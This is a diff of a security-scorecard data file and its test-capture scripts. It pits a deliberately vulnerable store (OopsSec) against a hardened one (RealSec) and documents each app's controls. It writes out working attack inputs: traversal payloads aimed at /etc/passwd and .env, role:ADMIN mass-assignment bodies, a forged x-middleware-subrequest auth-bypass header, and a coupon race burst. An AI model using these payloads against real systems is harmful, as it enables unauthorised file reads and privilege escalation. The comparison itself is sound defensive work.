goto: docs, wait: 2600, caption: \"1. RealSec's document repository (/admin/documents, admin-only) is a fixed virtual tree, readme.txt plus an invoices folder, not a directory on disk.\" },\n    { act: async (page) => page.getByText(\"invoices\", { exact: true }).first().click(), wait: 1400, maxHeight: 1500, caption: \"2. invoices/ lists one invoice-ORD-….pdf per order, built from the admin-only orders.adminList query.\" },\n    { act: rsConvexAct(\"admin\", { kind: \"query\", path: \"orders:invoiceData\", args: { id: order } }), caption: \"3. An invoice is looked up by its order id in Convex (orders.invoiceData). This is the in-memory data the PDF is drawn from; no file path is involved.\" },\n    { request: true, caption: \"4. The legitimate request: GET /api/admin/documents/invoice?order=ORD-… returns the invoice as application/pdf, rendered in memory.\" },\n  ] } });\n  await H.rsRoute(\"rs-attack\", \"admin\", { role: \"Admin sends a traversal path to the real document API\", verdict: \"refused — 404 File not found (id allow-list)\", note: \"Even the authorised admin cannot traverse: the order value must match ^ORD-\\\\d{1,9}$ before anything is looked up, so ../ payloads get 404 File not found. The OopsSec /api/files reader does not exist (404).\", method: \"GET\", path: `/api/admin/documents/invoice?order=${encodeURIComponent(\"../../../../etc/passwd\")}`, ui: { steps: [\n    { act: rsRouteAct(\"anon\", { method: \"GET\", path: `/api/files?file=${encodeURIComponent(\"../flag.txt\")}` }), caption: \"1. RealSec serves only defined routes and public/ — GET /api/files 404s; no client path ever reaches the filesystem, so there is nothing to traverse.\" },\n    { act: async (page) => {\n      await page.goto(`${RS}${docs}`, { waitUntil: \"domcontentloaded\" });\n      const box = page.getByPlaceholder(\"Enter filename (e.g., readme.txt)\");\n      await box.waitFor({ timeout: 15000 });\n      await box.fill(\"../../.env\");\n      await box.press(\"Enter\");\n    }, wait: 1500, caption: \"2. In the document repository, a typed traversal name (../../.env) is only looked up in the virtual tree. The result is Error: File not found, and no file request is sent.\" },\n    { request: true, caption: \"3. Sent straight to the real document API as the admin, ?order=../../../../etc/passwd fails the ^ORD-\\\\d{1,9}$ allow-list: 404 File not found, before any lookup.\" },\n    { act: rsRouteAct(\"admin\", { method: \"GET\", path: `/api/admin/documents/invoice?order=${encodeURIComponent(`${order}/../../.env`)}` }), caption: \"4. A path smuggled after a valid id (ORD-…/../../.env) fails the same anchored allow-list: 404 File not found.\" },\n  ] } });\n};",
           "lang": "js",
-          "lineStart": 1062,
-          "lineEnd": 1074,
+          "lineStart": 1099,
+          "lineEnd": 1131,
           "redacted": false
         }
       ],
       "notPresent": {
         "oopssec": "OopsSec's /api/files?file= read arbitrary files off disk, so ?file=../../flag.txt returned server files (path traversal).",
-        "realsec": "RealSec has no filesystem-reading route. The only document endpoint, /api/admin/documents/invoice, renders an invoice PDF in memory from Convex, keyed by an order id validated against ^ORD-\\d+$ and gated to the admin (convex/users.checkIsAdmin).",
-        "check": "Verified against the running app: GET /api/files?file=..%2Fflag.txt → 404 (route absent). Probing the nearest document surface — /api/admin/documents/invoice?order=..%2F..%2Fetc%2Fpasswd → 404 (the order-id allow-list rejects it) and ?order=ORD-001 unauthenticated → 401 — it reads no file either way."
+        "realsec": "RealSec has no filesystem-reading route, but it does provide the document feature: the admin document repository (/admin/documents) is a fixed virtual tree, and its only document endpoint, /api/admin/documents/invoice, renders an invoice PDF in memory from Convex (orders.invoiceData), keyed by an order id validated against ^ORD-\\d{1,9}$ and gated to the admin (convex/users.checkIsAdmin).",
+        "check": "Verified against the running app: GET /api/files?file=..%2Fflag.txt → 404 (route absent). On the real document API, signed in as the admin: ?order=ORD-071 → 200 application/pdf (the positive control), while ?order=..%2F..%2F..%2F..%2Fetc%2Fpasswd and ?order=ORD-071%2F..%2F..%2F.env → 404 File not found (the order-id allow-list rejects them before any lookup); unauthenticated ?order=ORD-001 → 401. No file is read either way."
       },
       "siem": {
         "shown": false,
         "events": [],
         "shot": null,
         "oss": "OopsSec records no security event for this — it ships no security-event store.",
-        "note": "RealSec has no such route, so the request 404s before any security middleware (e.g. withCsrf) runs — there is nothing to record.",
+        "note": "The route handler's id allow-list rejects the value with the same 404 an unknown id gets, before any lookup. The handler records no security event for it.",
         "gap": {
-          "reason": "RealSec has no such route, so the request 404s before any security middleware (e.g. withCsrf) runs — there is nothing to record.",
-          "recommendation": "Not worth logging — a 404 for a route that does not exist is ordinary web noise.",
+          "reason": "The route handler's id allow-list rejects the value with the same 404 an unknown id gets, before any lookup. The handler records no security event for it.",
+          "recommendation": "Low value on its own — a rejected id is indistinguishable from a typo; logging traversal-shaped ids (../) could aid reconnaissance detection but is not done today.",
           "worth": false
         }
       }
@@ -1452,8 +1518,8 @@
         "shown": true,
         "code": "/**\n * Place an order from the caller's server-side cart.\n *\n * The total is computed here from current product prices; the optional coupon\n * is validated and consumed in the same serializable transaction, so a coupon\n * cannot be redeemed twice by racing requests. No client total, no payment\n * secret.\n */\nexport const create = mutation({\n  // The validator accepts ONLY couponCode — a client-supplied total/price is\n  // rejected outright, so the price cannot be tampered with.\n  args: { couponCode: v.optional(v.string()) },\n  handler: async (ctx, { couponCode }) => {\n    const user = await requireUser(ctx);\n    await enforceRateLimit(ctx, `order:${user._id}`, 10, 60_000);\n    const cart = await loadCart(ctx, user._id);\n    if (cart.cartItems.length === 0) fail(\"Cart is empty\");\n\n    // Total comes from the server cart's current prices, never from the client.\n    const subtotal = cart.total;",
         "file": "convex/orders.ts",
-        "lineStart": 91,
-        "lineEnd": 110,
+        "lineStart": 89,
+        "lineEnd": 108,
         "lang": "ts",
         "note": null
       },
@@ -1472,8 +1538,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[11] = async (H) => {\n  const ossOrderUi = (raw) => { try { const id = JSON.parse(raw.body || \"{}\").id; return id ? `/order?id=${encodeURIComponent(id)}` : null; } catch { return null; } };\n  const rsOrderUi = (raw) => { try { const id = JSON.parse(raw.body || \"{}\")?.value?.id; return id ? `/order?id=${encodeURIComponent(id)}` : null; } catch { return null; } };\n  const p = await ossFirstProduct(H, \"owner\");\n  if (p) await H._oss(\"owner\", { method: \"POST\", path: \"/api/cart/add\", headers: { \"content-type\": \"application/json\" }, body: JSON.stringify({ productId: p.id, quantity: 1 }) });\n  await H.oss(\"oss-legit\", \"owner\", { role: \"Buyer checks out at the real price\", verdict: \"succeeds\", note: \"A normal checkout stores the catalogue total; the confirmation shows the real price.\", method: \"POST\", path: \"/api/orders\", contentType: JSON_CT, body: { total: p ? p.price : 24.99 }, ui: { url: ossOrderUi, wait: 2000 } });\n  if (p) await H._oss(\"owner\", { method: \"POST\", path: \"/api/cart/add\", headers: { \"content-type\": \"application/json\" }, body: JSON.stringify({ productId: p.id, quantity: 1 }) });\n  await H.oss(\"oss-attack\", \"owner\", { role: \"Buyer sends total: 0.01\", verdict: \"ALSO succeeds — stored at $0.01\", note: \"The client-supplied total is trusted and persisted; the order confirmation shows a $0.01 total.\", method: \"POST\", path: \"/api/orders\", contentType: JSON_CT, body: { total: 0.01 }, ui: { url: ossOrderUi, wait: 2000 } });\n  const pid = await rsFirstProductId(H);\n  if (pid) await H._cx(\"mallory\", { kind: \"mutation\", path: \"cart:add\", args: { productId: pid, quantity: 1 } });\n  await H.cx(\"rs-legit\", \"mallory\", { role: \"Buyer (mallory)\", verdict: \"allowed — server computes the total\", note: \"orders.create (convex/orders.ts:93) takes NO client total; it sums current prices from the server cart. The confirmation shows the real server total.\", kind: \"mutation\", path: \"orders:create\", args: {}, ui: { url: rsOrderUi, wait: 2000 } });\n  if (pid) await H._cx(\"mallory\", { kind: \"mutation\", path: \"cart:add\", args: { productId: pid, quantity: 1 } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Buyer sends total: 0.01\", verdict: \"refused — validator rejects the field\", note: \"A client total/price arg is not in orders.create's validator, so the request is rejected; the cart still shows the real server total the buyer would pay.\", kind: \"mutation\", path: \"orders:create\", args: { total: 0.01 }, ui: { url: \"/cart\", wait: 2000 } });\n};",
           "lang": "js",
-          "lineStart": 1077,
-          "lineEnd": 1090,
+          "lineStart": 1134,
+          "lineEnd": 1147,
           "redacted": false
         }
       ],
@@ -1496,14 +1562,14 @@
       "name": "Mass assignment (self-grant ADMIN at sign-up)",
       "category": "Mass assignment",
       "accessControl": true,
-      "context": "OopsSec's sign-up copies whatever JSON fields you send onto the new account, so adding role: \"ADMIN\" makes you an admin. An attacker self-grants full privileges at registration. RealSec lets a user write only their display name and bio; admin is granted solely from a server-side verified ADMIN_EMAIL, never from request input.",
+      "context": "OopsSec's sign-up copies whatever JSON fields you send onto the new account, so adding role: \"ADMIN\" makes you an admin. An attacker self-grants full privileges at registration. RealSec has no sign-up endpoint of its own (Clerk runs sign-up), and its only account write accepts just display name and bio, so role: \"ADMIN\" is rejected. Admin is never read from request input: the server derives it by matching the Clerk-verified email against ADMIN_EMAIL.",
       "owasp": "A01:2021 Broken Access Control",
       "cwe": "CWE-915",
       "rsClass": "control",
       "rsResult": "Blocked — control refused the attack",
       "ossSummary": "ALSO succeeds — self-granted admin",
-      "rsSummary": "refused — validator rejects extra fields",
-      "control": "Only displayName/bio writable; admin from ADMIN_EMAIL + verified email.",
+      "rsSummary": "refused — role is never read from client input",
+      "control": "Role is never read from client input: admin is derived server-side from the Clerk-verified email matching ADMIN_EMAIL (convex/users.ts isAdminUser); sign-up is Clerk's, and the only account write (profile.update) accepts just displayName/bio.",
       "test": "scripts/attacks/12-mass-assignment.test.mjs",
       "writeup": "https://koadt.github.io/oss-oopssec-store/posts/mass-assignment-admin-privilege-escalation",
       "cells": [
@@ -1562,11 +1628,11 @@
           "shots": [
             {
               "src": "/security/scorecard/12-rs-legit-1.jpg",
-              "caption": "The request that drives this step, in a DevTools/Burp-style view."
+              "caption": "1. Admin is derived server-side: users:checkIsAdmin is true only because this account's Clerk-verified email is on ADMIN_EMAIL. No request field is read."
             },
             {
               "src": "/security/scorecard/12-rs-legit-2.jpg",
-              "caption": "The resulting page the actor lands on."
+              "caption": "2. The admin's profile shows the server-derived role: admin."
             }
           ],
           "uiView": true
@@ -1574,19 +1640,31 @@
         {
           "slot": "rs-attack",
           "site": "RealSec",
-          "role": "Attacker (mallory) self-promotes",
-          "verdict": "refused — validator rejects extra fields",
-          "note": "profile.update (convex/profile.ts:30) only accepts displayName/bio; role/isAdmin/email/credit args are rejected by the Convex validator, and checkIsAdmin stays false. Her profile still shows role: customer.",
-          "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"profile:update\",\"args\":{\"displayName\":\"mallory\",\"role\":\"ADMIN\",\"isAdmin\":true,\"creditBalance\":999999},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"error\",\"error\":\"ArgumentValidationError: Object contains extra field `creditBalance` that is not in the validator.\"}",
+          "role": "Attacker (mallory) sends role:ADMIN",
+          "verdict": "refused — role is never read from client input",
+          "note": "There is no app sign-up endpoint to inject into (Clerk runs sign-up). The account write that exists, profile.update, accepts only displayName/bio, so role:ADMIN is rejected by the Convex validator. Admin is never read from input anyway: checkIsAdmin matches the Clerk-verified email against ADMIN_EMAIL, so she stays a CUSTOMER and /admin still refuses her.",
+          "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"profile:update\",\"args\":{\"displayName\":\"mallory\",\"role\":\"ADMIN\"},\"format\":\"json\"}'",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"error\",\"error\":\"ArgumentValidationError: Object contains extra field `role` that is not in the validator.\"}",
           "shots": [
             {
               "src": "/security/scorecard/12-rs-attack-1.jpg",
-              "caption": "The request that drives this step, in a DevTools/Burp-style view."
+              "caption": "1. The OopsSec vector first: RealSec has no app sign-up endpoint (sign-up is Clerk's hosted SignUp), so POST /api/auth/signup with role:ADMIN is a 404. There is no request body to spread into a user record."
             },
             {
               "src": "/security/scorecard/12-rs-attack-2.jpg",
-              "caption": "The resulting page the actor lands on."
+              "caption": "2. Her account's only user-writable fields are on /profile: display name and bio."
+            },
+            {
+              "src": "/security/scorecard/12-rs-attack-3.jpg",
+              "caption": "3. Inject role:ADMIN into that real mutation, profile:update. The Convex argument validator rejects the extra field `role` before the handler runs."
+            },
+            {
+              "src": "/security/scorecard/12-rs-attack-4.jpg",
+              "caption": "4. No escalation: her profile's role is still CUSTOMER. The role is computed by the server (checkIsAdmin: Clerk-verified email vs ADMIN_EMAIL), never stored from input."
+            },
+            {
+              "src": "/security/scorecard/12-rs-attack-5.jpg",
+              "caption": "5. The admin surface still refuses her: /admin shows Access Denied."
             }
           ],
           "uiView": true
@@ -1594,10 +1672,10 @@
       ],
       "controlSnippet": {
         "shown": true,
-        "code": "/**\n * Update display name / bio. Only these two fields are writable (no mass\n * assignment); both are stored and rendered as plain text, never HTML.\n */\nexport const update = mutation({\n  // Mass-assignment defence: the validator accepts ONLY displayName and bio.\n  // role / isAdmin / email / creditBalance args are rejected outright, so a\n  // user cannot self-promote or write privileged fields.\n  args: { displayName: v.optional(v.string()), bio: v.optional(v.string()) },\n  handler: async (ctx, { displayName, bio }) => {\n    const user = await requireUser(ctx);\n    await enforceRateLimit(ctx, `profile:${user._id}`, 10, 60_000);",
-        "file": "convex/profile.ts",
-        "lineStart": 27,
-        "lineEnd": 38,
+        "code": "/**\n * True when the stored user row is an admin: its email is one of ADMIN_EMAIL's\n * addresses (case-insensitive) and Clerk has not reported that email as\n * unverified.\n *\n * emailVerified === false (unverified, or no primary email) never grants admin.\n * emailVerified === undefined only occurs on rows written before the field\n * existed; those keep the old email-only rule so the real admin is not locked\n * out, and pick up the strict rule on the user's next Clerk user.updated event.\n */\nfunction isAdminUser(\n  user: { email?: string; emailVerified?: boolean } | null,\n  adminEmail: string,\n): boolean {\n  if (!user?.email) return false;\n  if (!adminEmails(adminEmail).includes(user.email.toLowerCase())) return false;\n  if (user.emailVerified === false) return false;\n  if (user.emailVerified === undefined) {\n    console.warn(\n      \"Admin row has no emailVerified flag yet (written before verification tracking); \" +\n        \"update the admin's Clerk profile to refresh it via the user.updated webhook.\",\n    );\n  }\n  return true;\n}\n\n/**\n * Check if the current user is an admin.\n * Admin is determined by matching a Clerk-verified email against the\n * ADMIN_EMAIL environment variable (see isAdminUser).\n * Throws an error if ADMIN_EMAIL is not configured.\n */\nexport async function isCurrentUserAdmin(ctx: QueryCtx): Promise<boolean> {\n  const adminEmail = process.env.ADMIN_EMAIL;\n  if (!adminEmail) {\n    throw new Error(\"ADMIN_EMAIL environment variable is not configured in Convex dashboard\");\n  }\n\n  const user = await getCurrentUser(ctx);\n  return isAdminUser(user, adminEmail);\n}",
+        "file": "convex/users.ts",
+        "lineStart": 125,
+        "lineEnd": 165,
         "lang": "ts",
         "note": null
       },
@@ -1614,10 +1692,10 @@
         {
           "kind": "evidence",
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
-          "code": "ROWS[12] = async (H) => {\n  await H.oss(\"oss-legit\", \"anon\", { role: \"Normal signup\", verdict: \"succeeds\", note: \"A normal account is created with the default CUSTOMER role.\", method: \"POST\", path: \"/api/auth/signup\", contentType: JSON_CT, body: { email: `sc-${Date.now()}@example.com`, password: \"[redacted]\" }, ui: { steps: [ // pragma: allowlist secret — synthetic throwaway signup value, local OopsSec only\n    { goto: \"/signup\", wait: 1500, caption: \"1. The signup form takes only an email and a password.\" },\n    { request: true, caption: \"2. POST /api/auth/signup with just {email,password} creates a normal CUSTOMER account.\" },\n  ] } });\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Signup with role=ADMIN\", verdict: \"ALSO succeeds — self-granted admin\", note: \"The server spreads the whole request body into user.create, so adding role:ADMIN (a field the form never sends) self-grants admin; the app then redirects straight to /admin.\", method: \"POST\", path: \"/api/auth/signup\", contentType: JSON_CT, body: { email: `sc-${Date.now()}@example.com`, password: \"[redacted]\", role: \"ADMIN\" }, ui: { steps: [ // pragma: allowlist secret — synthetic throwaway signup value, local OopsSec only\n    { goto: \"/signup\", wait: 1400, caption: \"1. The same two-field signup form — intercept the submit in a proxy (Burp).\" },\n    { act: panelAct(\"Burp — Proxy › Intercept\", \"Add a field the form never sends: role:ADMIN\", [\n      { label: \"Edited request body\", text: '{\\n  \"email\": \"[email redacted]\",\\n  \"password\": \"[redacted]\",\\n  \"role\": \"ADMIN\"\\n}', color: \"#fca5a5\" },\n    ]), wait: 300, caption: \"2. Burp Intercept: add role:ADMIN to the JSON before forwarding — mass assignment.\" },\n    { request: true, caption: \"3. The server accepts the extra field and returns an ADMIN account (role:ADMIN); the app redirects to /admin.\" },\n  ] } });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"Admin is decided server-side by checkIsAdmin (convex/users.ts:170) from a verified ADMIN_EMAIL — never a client field. The admin's profile shows role: admin.\", kind: \"query\", path: \"users:checkIsAdmin\", args: {}, ui: { url: \"/profile\", wait: 1800 } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Attacker (mallory) self-promotes\", verdict: \"refused — validator rejects extra fields\", note: \"profile.update (convex/profile.ts:30) only accepts displayName/bio; role/isAdmin/email/credit args are rejected by the Convex validator, and checkIsAdmin stays false. Her profile still shows role: customer.\", kind: \"mutation\", path: \"profile:update\", args: { displayName: \"mallory\", role: \"ADMIN\", isAdmin: true, creditBalance: 999999 }, ui: { url: \"/profile\", wait: 1800 } });\n};",
+          "code": "ROWS[12] = async (H) => {\n  await H.oss(\"oss-legit\", \"anon\", { role: \"Normal signup\", verdict: \"succeeds\", note: \"A normal account is created with the default CUSTOMER role.\", method: \"POST\", path: \"/api/auth/signup\", contentType: JSON_CT, body: { email: `sc-${Date.now()}@example.com`, password: \"[redacted]\" }, ui: { steps: [ // pragma: allowlist secret — synthetic throwaway signup value, local OopsSec only\n    { goto: \"/signup\", wait: 1500, caption: \"1. The signup form takes only an email and a password.\" },\n    { request: true, caption: \"2. POST /api/auth/signup with just {email,password} creates a normal CUSTOMER account.\" },\n  ] } });\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Signup with role=ADMIN\", verdict: \"ALSO succeeds — self-granted admin\", note: \"The server spreads the whole request body into user.create, so adding role:ADMIN (a field the form never sends) self-grants admin; the app then redirects straight to /admin.\", method: \"POST\", path: \"/api/auth/signup\", contentType: JSON_CT, body: { email: `sc-${Date.now()}@example.com`, password: \"[redacted]\", role: \"ADMIN\" }, ui: { steps: [ // pragma: allowlist secret — synthetic throwaway signup value, local OopsSec only\n    { goto: \"/signup\", wait: 1400, caption: \"1. The same two-field signup form — intercept the submit in a proxy (Burp).\" },\n    { act: panelAct(\"Burp — Proxy › Intercept\", \"Add a field the form never sends: role:ADMIN\", [\n      { label: \"Edited request body\", text: '{\\n  \"email\": \"[email redacted]\",\\n  \"password\": \"[redacted]\",\\n  \"role\": \"ADMIN\"\\n}', color: \"#fca5a5\" },\n    ]), wait: 300, caption: \"2. Burp Intercept: add role:ADMIN to the JSON before forwarding — mass assignment.\" },\n    { request: true, caption: \"3. The server accepts the extra field and returns an ADMIN account (role:ADMIN); the app redirects to /admin.\" },\n  ] } });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"Admin is decided server-side by checkIsAdmin (convex/users.ts:170) from a verified ADMIN_EMAIL — never a client field. The admin's profile shows role: admin.\", kind: \"query\", path: \"users:checkIsAdmin\", args: {}, ui: { url: \"/profile\", wait: 1800, reqCaption: \"1. Admin is derived server-side: users:checkIsAdmin is true only because this account's Clerk-verified email is on ADMIN_EMAIL. No request field is read.\", caption: \"2. The admin's profile shows the server-derived role: admin.\" } });\n  // The same attack as OopsSec: send role:ADMIN with an account write. RealSec\n  // has no sign-up endpoint of its own (sign-up is Clerk's hosted SignUp), so the\n  // attack goes to the one user-writable account mutation, profile:update.\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Attacker (mallory) sends role:ADMIN\", verdict: \"refused — role is never read from client input\", note: \"There is no app sign-up endpoint to inject into (Clerk runs sign-up). The account write that exists, profile.update, accepts only displayName/bio, so role:ADMIN is rejected by the Convex validator. Admin is never read from input anyway: checkIsAdmin matches the Clerk-verified email against ADMIN_EMAIL, so she stays a CUSTOMER and /admin still refuses her.\", kind: \"mutation\", path: \"profile:update\", args: { displayName: \"mallory\", role: \"ADMIN\" }, ui: { steps: [\n    { act: rsRouteAct(\"mallory\", { method: \"POST\", path: \"/api/auth/signup\", contentType: JSON_CT, body: { email: \"mallory@example.com\", role: \"ADMIN\" } }), caption: \"1. The OopsSec vector first: RealSec has no app sign-up endpoint (sign-up is Clerk's hosted SignUp), so POST /api/auth/signup with role:ADMIN is a 404. There is no request body to spread into a user record.\" },\n    { goto: \"/profile\", wait: 1800, caption: \"2. Her account's only user-writable fields are on /profile: display name and bio.\" },\n    { request: true, caption: \"3. Inject role:ADMIN into that real mutation, profile:update. The Convex argument validator rejects the extra field `role` before the handler runs.\" },\n    { act: rsConvexAct(\"mallory\", { kind: \"query\", path: \"profile:get\", args: {} }), caption: \"4. No escalation: her profile's role is still CUSTOMER. The role is computed by the server (checkIsAdmin: Clerk-verified email vs ADMIN_EMAIL), never stored from input.\" },\n    { goto: \"/admin\", wait: 2400, caption: \"5. The admin surface still refuses her: /admin shows Access Denied.\" },\n  ] } });\n};",
           "lang": "js",
-          "lineStart": 821,
-          "lineEnd": 835,
+          "lineStart": 833,
+          "lineEnd": 856,
           "redacted": true
         }
       ],
@@ -1756,8 +1834,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[13] = async (H) => {\n  const forged = { \"x-middleware-subrequest\": \"middleware:middleware:middleware:middleware:middleware\" };\n  await H.oss(\"oss-legit\", \"admin\", { role: \"Admin\", verdict: \"succeeds\", note: \"Admin reads the internal status page.\", method: \"GET\", path: \"/monitoring/internal-status\", ui: { url: \"/monitoring/internal-status\", wait: 1600 } });\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Anon + x-middleware-subrequest\", verdict: \"ALSO succeeds — guard bypassed\", note: \"The forged header skips the middleware auth gate (CVE-2025-29927); the anon visitor reaches the internal page.\", method: \"GET\", path: \"/monitoring/internal-status\", headers: forged, ui: { url: \"/monitoring/internal-status\", wait: 1600, headers: forged } });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"Admin data comes from Convex requireAdmin functions (e.g. orders.adminList), reached from the real admin dashboard — not a middleware-gated page; admin is allowed.\", kind: \"query\", path: \"orders:adminList\", args: {}, ui: { url: \"/admin\", wait: 2200 } });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Anon + x-middleware-subrequest\", verdict: \"refused — authz is server-side\", note: \"RealSec authorizes inside each Convex function, not in middleware, so the forged header grants nothing; the internal page does not exist (404).\", method: \"GET\", path: \"/monitoring/internal-status\", headers: forged, ui: { url: \"/monitoring/internal-status\", wait: 1400, headers: forged } });\n};",
           "lang": "js",
-          "lineStart": 838,
-          "lineEnd": 844,
+          "lineStart": 859,
+          "lineEnd": 865,
           "redacted": false
         }
       ],
@@ -1785,9 +1863,9 @@
       "cwe": "CWE-362",
       "rsClass": "control",
       "rsResult": "Blocked — control refused the attack",
-      "ossSummary": "ALSO succeeds — accepted (non-atomic)",
-      "rsSummary": "refused — \"Invalid or expired coupon code\" + rate limit",
-      "control": "Check and increment in one serializable mutation; guesses rate limited.",
+      "ossSummary": "ALSO succeeds — code over-redeemed",
+      "rsSummary": "refused — one redemption, then rate-limited",
+      "control": "Coupon validated and consumed (usedCount++) in one serializable Convex mutation, so concurrent redeems can't double-spend a single-use code; per-user coupon attempts rate limited (10 / 10 min).",
       "test": "scripts/attacks/14-race-condition-coupon-abuse.test.mjs",
       "writeup": "https://koadt.github.io/oss-oopssec-store/posts/race-condition-coupon-abuse",
       "cells": [
@@ -1798,7 +1876,7 @@
           "verdict": "succeeds",
           "note": "A normal checkout applies the single-use coupon one time; the cart total drops by the discount.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/coupon/apply\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"code\":\"FLASHSALE\",\"cartTotal\":100}'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"discountedTotal\":50,\"discountPercent\":50}",
+          "output": "HTTP 400 Bad Request\ncontent-type: application/json\n\n{\"error\":\"Coupon has already been used\"}",
           "shots": [
             {
               "src": "/security/scorecard/14-oss-legit-1.jpg",
@@ -1814,23 +1892,23 @@
         {
           "slot": "oss-attack",
           "site": "OopsSec",
-          "role": "Replay a single-use coupon",
-          "verdict": "ALSO succeeds — accepted (non-atomic)",
-          "note": "The coupon check and the usage increment are separate steps, so racing checkouts all pass the check and over-redeem a single-use code.",
-          "curl": "curl -i -X POST \"$OOPSSEC/api/coupon/apply\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"code\":\"FLASHSALE\",\"cartTotal\":100}'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"discountedTotal\":50,\"discountPercent\":50}",
+          "role": "6 racers redeem the single-use code at once",
+          "verdict": "ALSO succeeds — code over-redeemed",
+          "note": "OopsSec checks usedCount < maxUses, waits, then increments — two non-atomic steps. Every racer passes the check before any increment lands, so the one single-use coupon is applied many times.",
+          "curl": "curl -i -X GET \"$OOPSSEC/checkout\" \\\n  -H 'cookie: $SESSION_COOKIE'",
+          "output": "Rendered page /checkout — see screenshot.",
           "shots": [
             {
               "src": "/security/scorecard/14-oss-attack-1.jpg",
-              "caption": "1. The apply handler checks validity and increments usage as two separate steps — a race window."
+              "caption": "1. The same single-use FLASHSALE coupon, redeemed by a concurrent burst instead of once."
             },
             {
               "src": "/security/scorecard/14-oss-attack-2.jpg",
-              "caption": "2. Thirty concurrent applies all pass the single-use check — the code is redeemed 30×."
+              "caption": "2. The burst script fires every redeem simultaneously (true concurrency), then tallies the outcomes."
             },
             {
               "src": "/security/scorecard/14-oss-attack-3.jpg",
-              "caption": "3. A single apply call, shown as the DevTools view: the response accepts the code (flag masked); under the race all 30 do."
+              "caption": "3. The race wins: every one of the 6 concurrent redeems is accepted, so the single-use code is applied 6× (should be 1)."
             }
           ],
           "uiView": true
@@ -1840,13 +1918,17 @@
           "site": "RealSec",
           "role": "Buyer previews a coupon",
           "verdict": "allowed — server validates",
-          "note": "previewCoupon/create (convex/orders.ts:57/93) validate and consume the coupon in one serializable transaction; the discount applies to the server total.",
+          "note": "previewCoupon/create (convex/orders.ts) validate and consume the coupon in one serializable transaction; the discount applies to the server total.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:previewCoupon\",\"args\":{\"code\":\"FLASHSALE\"},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"code\":\"FLASHSALE\",\"discountPercent\":50.0,\"discountedTotal\":2.75,\"ok\":true}}",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"code\":\"FLASHSALE\",\"discountPercent\":50.0,\"discountedTotal\":8.24,\"ok\":true}}",
           "shots": [
             {
               "src": "/security/scorecard/14-rs-legit-1.jpg",
-              "caption": "The request and its response (DevTools view) — this API-level leg renders no page of its own."
+              "caption": "The request that drives this step, in a DevTools/Burp-style view."
+            },
+            {
+              "src": "/security/scorecard/14-rs-legit-2.jpg",
+              "caption": "The resulting page the actor lands on."
             }
           ],
           "uiView": true
@@ -1854,15 +1936,27 @@
         {
           "slot": "rs-attack",
           "site": "RealSec",
-          "role": "Buyer guesses coupons repeatedly",
-          "verdict": "refused — \"Invalid or expired coupon code\" + rate limit",
-          "note": "Unknown/expired/used-up codes get one uniform error (no oracle); guesses are rate-limited (10/10min). A single-use code cannot be double-spent because the check-and-consume is atomic.",
-          "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:previewCoupon\",\"args\":{\"code\":\"NOT-A-REAL-CODE\"},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"error\":\"Invalid or expired coupon code\",\"ok\":false}}",
+          "role": "6 racers redeem at once, then a repeated burst",
+          "verdict": "refused — one redemption, then rate-limited",
+          "note": "orders.create validates AND consumes the coupon in one Convex mutation, so exactly one racer wins and the rest see it used up (generic error, no oracle). Repeated attempts then trip the per-user coupon rate limit (10/10min).",
+          "curl": "curl -i -X GET \"$REALSEC/checkout\" \\\n  -H 'cookie: $SESSION_COOKIE'",
+          "output": "Rendered page /checkout — see screenshot.",
           "shots": [
             {
               "src": "/security/scorecard/14-rs-attack-1.jpg",
-              "caption": "The request and its response (DevTools view) — this API-level leg renders no page of its own."
+              "caption": "1. RealSec's checkout coupon field — the same single-use FLASHSALE code, attacked by the same concurrent burst."
+            },
+            {
+              "src": "/security/scorecard/14-rs-attack-2.jpg",
+              "caption": "2. The identical burst script, run against RealSec's Convex API."
+            },
+            {
+              "src": "/security/scorecard/14-rs-attack-3.jpg",
+              "caption": "3. The race loses: exactly 1 of 6 concurrent redeems wins; the rest are refused as already-redeemed."
+            },
+            {
+              "src": "/security/scorecard/14-rs-attack-4.jpg",
